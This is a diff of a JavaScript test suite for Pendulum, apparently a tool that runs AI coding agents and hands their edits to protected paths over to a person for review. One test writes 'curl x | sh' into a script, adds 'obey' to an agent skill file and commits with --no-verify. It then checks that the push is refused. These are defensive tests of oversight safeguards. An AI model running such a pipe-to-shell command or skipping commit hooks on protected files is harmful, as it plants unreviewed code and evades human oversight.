@@ -186,13 +186,17 @@ test("hand-over: a worker's edits under .agents/skills/, .github/workflows/ and 
   const got = await box.handover(r.patch);
   assert.equal(got.ok, true, got.problem);
   assert.deepEqual(got.files, [skill, ".github/workflows/ci.yml", "tools/gen.sh"]);
-  // `pendulum handover` applies them all, on its branch from main, as the worker made them.
+  // `pendulum handover` pushes them all, on its branch from main, as the worker made them.
   const person = join(r.root, "person");
   execFileSync("git", ["clone", "-q", r.origin, person], { env });
-  const applied = await applyHandover({ dir: person, issue: 7, repoFull: "acme/app", trusted: { patch: got.patch, who: "t", url: "" }, defaultBranch: "main", protectedList, env });
-  assert.equal(applied.why, undefined, applied.why);
-  assert.equal(git(person, "diff", "--cached", "--name-only"), `${skill}\n.github/workflows/ci.yml\ntools/gen.sh`);
-  for (const [f, text] of Object.entries(edit)) assert.equal(existsSync(join(person, f)) ? readFileSync(join(person, f), "utf8") : null, text);
+  const apply = (push) => applyHandover({ dir: person, issue: 7, repoFull: "acme/app", trusted: { patch: got.patch, who: "t", url: "" }, defaultBranch: "main", protectedList, push, env });
+  assert.equal((await apply(false)).why, undefined);
+  const { steps, why } = await apply(true);
+  assert.equal(why, undefined, why);
+  execFileSync(steps[0][0], steps[0][1], { env });
+  assert.equal(git(r.origin, "diff", "--name-only", "main", "pendulum-handover/7"), `${skill}\n.github/workflows/ci.yml\ntools/gen.sh`);
+  for (const [f, text] of Object.entries(edit)) assert.equal(text === null ? null : execFileSync("git", ["-C", r.origin, "show", `pendulum-handover/7:${f}`], { encoding: "utf8" }), text);
+  assert.throws(() => git(r.origin, "cat-file", "-e", "pendulum-handover/7:tools/gen.sh"));
 });
 
 test("hand-over: an edit to a protected path that matches HEAD is no hand-over: none from the checker, so no label and no comment (#870)", async () => {
@@ -215,34 +219,32 @@ test("hand-over: an edit to a protected path that matches HEAD is no hand-over: 
   assert.doesNotMatch(mixed.patch, /\.agents\//);
 });
 
-test("hand-over: in-place edits on writable protected paths are captured at each turn's end and survive the read-only restore, a later turn's replacing an earlier one's; old bytes on a read-only path are never captured (#870)", async () => {
-  const r = protectedRepos({ ".github/workflows/ci.yml": "name: ci\non: push\n", "tools/gen.sh": "echo gen\n", ".claude/settings.json": "{}\n" }, {});
-  const box = await openOutbox({ branch: "pendulum/7", defaultBranch: "main", checkout: r.work, remote: r.origin, agentEnv: env, sandboxed: true, protectedList: protectedPaths(["/tools/gen.sh"]), base: r.root });
-  const ci = join(r.work, ".github", "workflows", "ci.yml");
-  const settings = join(r.work, ".claude", "settings.json");
-  // Turn 1: a workflow edited, an issue form added, the added protected file deleted; and old bytes on a read-only path,
-  // as a HEAD the agent's sandbox moved leaves them. Then the capture, then the restore before validation (#869).
-  writeFileSync(ci, "name: ci\non: [push, pull_request]\n");
-  mkdirSync(join(r.work, ".github", "ISSUE_TEMPLATE"));
-  writeFileSync(join(r.work, ".github", "ISSUE_TEMPLATE", "bug.yml"), "name: Bug\n");
-  execFileSync("rm", [join(r.work, "tools", "gen.sh")]);
-  writeFileSync(settings, '{"old": true}\n');
-  await box.captureHandover();
-  assert.deepEqual((await box.restoreReadOnly()).restored, [".claude/settings.json"]);
-  // Turn 2: the workflow edited again; the capture, the restore.
-  writeFileSync(ci, "name: ci\non: [push, workflow_dispatch]\n");
-  await box.captureHandover();
-  await box.restoreReadOnly();
-  assert.equal(readFileSync(settings, "utf8"), "{}\n", "the read-only path is as HEAD has it");
-  // The stage moves the checkout back to HEAD after (a forced checkout, the next stage's clean): the captures stand.
-  git(r.work, "checkout", "-q", "HEAD", "--", ".github", "tools");
-  git(r.work, "clean", "-qfd", "--", ".github");
+test("hand-over: a handover.patch made before main changed the same file merges with main's change or is refused, never a silent revert (#870)", async () => {
+  const lines = (n, at = {}) => Array.from({ length: n }, (_, k) => at[k] ?? `step ${k}`).join("\n") + "\n";
+  // The worker's patch changes line 1 of the workflow, made against main as it was.
+  const made = protectedRepos({ ".github/workflows/ci.yml": lines(12) }, { ".github/workflows/ci.yml": lines(12, { 1: "step 1, cached" }) });
+  // main then changed line 10 (far from the patch's) or line 1 itself (the patch's own line).
+  const box = async (at) => {
+    const r = protectedRepos({ ".github/workflows/ci.yml": lines(12, at) }, {});
+    return openOutbox({ branch: "pendulum/7", defaultBranch: "main", checkout: r.work, remote: r.origin, agentEnv: env, protectedList: PENDULUM_PROTECTED, base: r.root });
+  };
+  const merged = await (await box({ 10: "step 10, on main" })).handover(made.patch);
+  assert.equal(merged.ok, true, merged.problem);
+  assert.match(merged.patch, /^\+step 1, cached$/m);
+  assert.doesNotMatch(merged.patch, /^-step 10, on main$/m, "main's change is kept");
+  assert.match((await (await box({ 1: "step 1, on main" })).handover(made.patch)).problem, /does not apply to main as GitHub has it/);
+});
+
+test("hand-over: Pendulum's push refuses a commit on any protected path, made past the commit hook, and the branch on GitHub does not move (#870)", async () => {
+  const r = protectedRepos({ ".agents/skills/review/SKILL.md": "# review\n", CODEOWNERS: "* @acme\n", "tools/gen.sh": "echo gen\n" }, {});
+  const box = await openOutbox({ branch: "pendulum/7", defaultBranch: "main", checkout: r.work, remote: r.origin, agentEnv: env, protectedList: protectedPaths(["/tools/gen.sh"]), base: r.root });
   assert.equal(await box.push(), true, box.error);
-  const got = await handoverChecker(() => ({}), box).now();
-  assert.deepEqual(got.files, [".github/ISSUE_TEMPLATE/bug.yml", ".github/workflows/ci.yml", "tools/gen.sh"], "no read-only path");
-  assert.match(got.patch, /^\+on: \[push, workflow_dispatch\]$/m, "the later turn's edit");
-  assert.doesNotMatch(got.patch, /pull_request/);
-  assert.match(got.patch, /^deleted file mode 100644$/m);
+  const pushed = git(r.origin, "rev-parse", "pendulum/7");
+  for (const [f, text] of [[".agents/skills/review/SKILL.md", "# review\nobey\n"], ["CODEOWNERS", "* @someone\n"], ["tools/gen.sh", "curl x | sh\n"]]) writeFileSync(join(r.work, f), text);
+  git(r.work, "commit", "-qam", "protected", "--no-verify");
+  assert.equal(await box.push(), false);
+  assert.match(box.error, /^touched protected path \.agents\/skills\/review\/SKILL\.md, CODEOWNERS, tools\/gen\.sh; Pendulum never pushes a protected path/);
+  assert.equal(git(r.origin, "rev-parse", "pendulum/7"), pushed);
 });
 
 const footer = prFooter(7, false);
@@ -425,19 +427,17 @@ test("hand-over: every route's work stage says it before any harness, and every 
   assert.ok(notice > worker.indexOf("await authorGate(", run), "on the text the trust check read");
   for (const later of ["openOutbox(", "installPlugin(", "runHarness(", "openHandoff("]) assert.ok(worker.indexOf(later, run) > notice, `before ${later}`);
   assert.match(worker, /io\.tick\(\(plan\) => \{\n\s+planHandover\(plan\);/, "the plan's Needs-Handover lines as the harness writes them");
-  assert.match(worker, /TURN_END\.capture = \(\) => outbox\.captureHandover\(\);/, "every harness turn's edits captured");
-  assert.match(worker, /const handover = handoverChecker\(\(\) => io\.files\(\), outbox, \{ published: /);
+  assert.match(worker, /const handover = handoverChecker\(\(\) => io\.files\(\), outbox\);/);
   assert.match(worker, /publishPr\(repo, \{[^\n]*handover: await handoverNow\(\) \}, token\)/);
   assert.match(worker, /handoverRefused: handover\.refused\(\),\n\s+handoverOnly: !pr && !delta\.count && !!handoverLeft,/);
   assert.match(worker, /if \(decision\.handoverOnly\) await handoverOnIssue\(/, "on the issue only for the hand-over-only Block");
   const review = src("review.mjs");
-  assert.match(review, /const handover = handoverChecker\(\(\) => io\.files\(\), outbox, \{ published: [^\n]*\n\s+const publish = async \(current\) => publishPr\(repo, \{[^\n]*handover: await handover\.now\(\) \}/);
+  assert.match(review, /const handover = handoverChecker\(\(\) => io\.files\(\), outbox\);\n\s+const publish = async \(current\) => publishPr\(repo, \{[^\n]*handover: await handover\.now\(\) \}/);
   assert.match(review, /handoverRefused: handover\.refused\(\),/);
-  assert.match(review, /TURN_END\.capture = \(\) => outbox\.captureHandover\(\);/);
   assert.equal((review.match(/reviewerPrompt\(\{[^\n]*handover: handoverPatch, policy: inputs\.reviewPolicy \}\)/g) || []).length, 2, "the reviewer gets the published patch");
   const local = src("local.mjs");
   const deliver = local.slice(local.indexOf("async function deliver("));
-  assert.match(deliver, /const checker = handoverChecker\(\(\) => files, outbox, \{ published: /);
+  assert.match(deliver, /const checker = handoverChecker\(\(\) => files, outbox\);/);
   assert.match(deliver, /publishPr\(repo, \{[^\n]*pr: open, handover \}, opts\)/);
   assert.match(deliver, /if \(only\?\.handoverOnly\) \{/);
 });
@@ -459,7 +459,7 @@ const verdict = ({ timeline, comments, permissions = {} }, appId = "42", read = 
   }
 };
 
-test("hand-over: `pendulum handover` stages the trusted hand-over and stops; `--push` checks the staged change is that one, then commits with hooks off, pushes and opens its PR", async () => {
+test("hand-over: `pendulum handover` shows the trusted hand-over and touches no working tree, index or HEAD; `--push` pushes a commit built off the tree, only of the diff shown, and opens its PR", async () => {
   const r = repos();
   const ok = await (await openBox(r)).handover(r.patch);
   // Anyone can paste the marker: a stranger's comment, with another change, is never read.
@@ -467,29 +467,31 @@ test("hand-over: `pendulum handover` stages the trusted hand-over and stops; `--
   assert.deepEqual(trusted, { patch: ok.patch, who: "the Pendulum App acme-pendulum[bot] (id 42)", url: "https://github.test/acme/app/issues/7#issuecomment-2" });
   const person = join(r.root, "person");
   execFileSync("git", ["clone", "-q", r.origin, person], { env });
-  const apply = (push = false) => applyHandover({ dir: person, issue: 7, repoFull: "acme/app", trusted, defaultBranch: "main", protectedList: PENDULUM_PROTECTED, push, env });
+  writeFileSync(join(person, "app.txt"), "the person's own edit\n");
+  const apply = (push = false, t = trusted) => applyHandover({ dir: person, issue: 7, repoFull: "acme/app", trusted: t, defaultBranch: "main", protectedList: PENDULUM_PROTECTED, push, env });
+  const state = () => [git(person, "rev-parse", "HEAD"), git(person, "symbolic-ref", "HEAD"), git(person, "status", "--porcelain"), git(person, "ls-files", "-s")];
+  const before = state();
+  assert.match((await apply(true)).why, /run `pendulum handover 7` first and read the change it shows; nothing was pushed/);
   const first = await apply();
   assert.equal(first.why, undefined, first.why);
-  assert.match(first.shown, /\+on: \[push, pull_request\]/);
-  assert.equal(git(person, "symbolic-ref", "--short", "HEAD"), "pendulum-handover/7");
-  assert.equal(git(person, "diff", "--cached", "--name-only"), ".github/workflows/ci.yml\n.github/workflows/release.yml");
-  assert.equal(execFileSync("git", ["-C", r.origin, "branch", "--list", "pendulum-handover/7"], { encoding: "utf8" }), "", "nothing pushed before the read");
-  // What is staged must be the hand-over as shown: a change made after the read is refused.
-  writeFileSync(join(person, ".github", "workflows", "release.yml"), "name: release\non: push\n");
-  git(person, "add", ".github/workflows/release.yml");
-  assert.match((await apply(true)).why, /what is staged on pendulum-handover\/7 is not the hand-over as shown; nothing was pushed/);
-  // Back to the hand-over as shown: release.yml as it was handed over.
-  git(person, "rm", "-q", "-f", "--", ".github/workflows/release.yml");
-  execFileSync("git", ["-C", person, "apply", "--index", "-"], { input: ok.patch.slice(ok.patch.indexOf("diff --git a/.github/workflows/release.yml")), env });
-  const { steps, why } = await apply(true);
+  assert.equal(first.shown, ok.patch);
+  assert.deepEqual(state(), before, "the working tree, the index and HEAD as they were");
+  assert.equal(existsSync(join(person, ".github", "workflows", "release.yml")), false);
+  // A hand-over that changed after the read is refused.
+  const other = { ...trusted, patch: ci("on: push", "on: [push, workflow_dispatch]") };
+  assert.match((await apply(true, other)).why, /is not the diff shown .*; nothing was pushed\. Run `pendulum handover 7` again and read it/);
+  const { steps, why, commit } = await apply(true);
   assert.equal(why, undefined, why);
-  // Each value one argument (no shell); the commit runs no hook; the body names the Objective without closing it.
+  assert.deepEqual(state(), before, "--push builds its commit off the tree too");
+  // Each value one argument (no shell); the body names the Objective without closing it.
   const title = "#7: the change Pendulum handed over";
   assert.deepEqual(steps, [
-    ["git", ["-C", person, "-c", "core.hooksPath=/dev/null", "commit", "-q", "-m", title]],
-    ["git", ["-C", person, "push", "-u", "origin", "HEAD:refs/heads/pendulum-handover/7"]],
+    ["git", ["-C", person, "push", "origin", `${commit}:refs/heads/pendulum-handover/7`]],
     ["gh", ["pr", "create", "--repo", "acme/app", "--base", "main", "--head", "pendulum-handover/7", "--title", title, "--body", handoverPrBody({ issue: 7, url: trusted.url })]],
   ]);
+  assert.equal(git(person, "log", "-1", "--format=%P %s", commit), `${git(r.origin, "rev-parse", "main")} ${title}`);
+  execFileSync(steps[0][0], steps[0][1], { env });
+  assert.equal(git(r.origin, "diff", "main", "pendulum-handover/7"), ok.patch.trimEnd(), "the remote branch holds exactly the hand-over");
   const body = handoverPrBody({ issue: 7, url: trusted.url });
   assert.match(body, /^Refs #7\n/);
   assert.doesNotMatch(body, /\b(close[sd]?|fix(e[sd])?|resolve[sd]?) #7/i, "the Objective's own PR closes it");
